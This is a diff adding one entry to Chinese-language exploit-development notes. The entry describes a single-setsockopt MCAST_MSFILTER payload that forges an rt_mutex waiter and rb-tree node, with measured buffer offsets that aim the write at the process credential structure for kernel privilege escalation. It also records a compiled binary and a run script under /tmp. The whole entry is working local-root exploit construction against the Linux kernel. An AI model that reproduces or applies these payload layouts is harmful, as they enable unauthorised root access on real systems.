@@ -5750,3 +5750,19 @@ opt=46 = MCAST_MSFILTER 对应 struct group_filter：
 ⇒ 附带好处：family 不再压在 waiter+0x08，组合载体里 pselect 的"覆盖"变成双保险而非必需
 二进制 /tmp/glf.p4 md5 见下
 ```
+
+## A436（round 1117）CLEAN1 改造成**单一 MCAST** 完整载体（264B 装下三块）
+```
+布局（buf = 栈基+0x3c60，waiter = buf+0x80，全部实测关系）：
+  mirror @ buf+0x00 : wait_lock=0 / rb_root.rb_node=X / leftmost=X / owner=0
+    ★ gf_group.ss_family 写 buf+0x08 ⇒ 落在 wait_lock 与 rb_root 之间的 padding，无害
+  X      @ buf+0x30 : pc/right/left=0, lock=mirror, prio=200, deadline=0
+  waiter @ buf+0x80 : tree.pc=((g_my_cred+4)-8)|RED, rb_right=0, rb_left=0,
+                      task=g_task, lock=mirror, prio=110, deadline=0
+    ★ gf_fmode @ buf+0x88 = 0（MCAST_INCLUDE）⇒ 正好就是 waiter.tree.rb_right = 0 ✓
+    ★ gf_numsrc @ buf+0x8c = 0 ⇒ rb_right 高 4 字节也为 0 ✓
+⇒ 不需要 pselect 参与，单次 setsockopt 就能同时满足：less(waiter110, X200)=true（requeue=1 ⇒ 写发生）
+   以及 enqueue 的 parent=X（我们控制的内存）⇒ 不再有 NULL+0x48
+改动：waiter 段从 0x90 回滚到 0x80（A430 的偏移假设作废）；family@0x88 改成 0
+二进制 /tmp/glf.p5 md5=60ad3cee23279ffcd1cb0d774754ba31；脚本 tmp/root/try_n.sh
+```
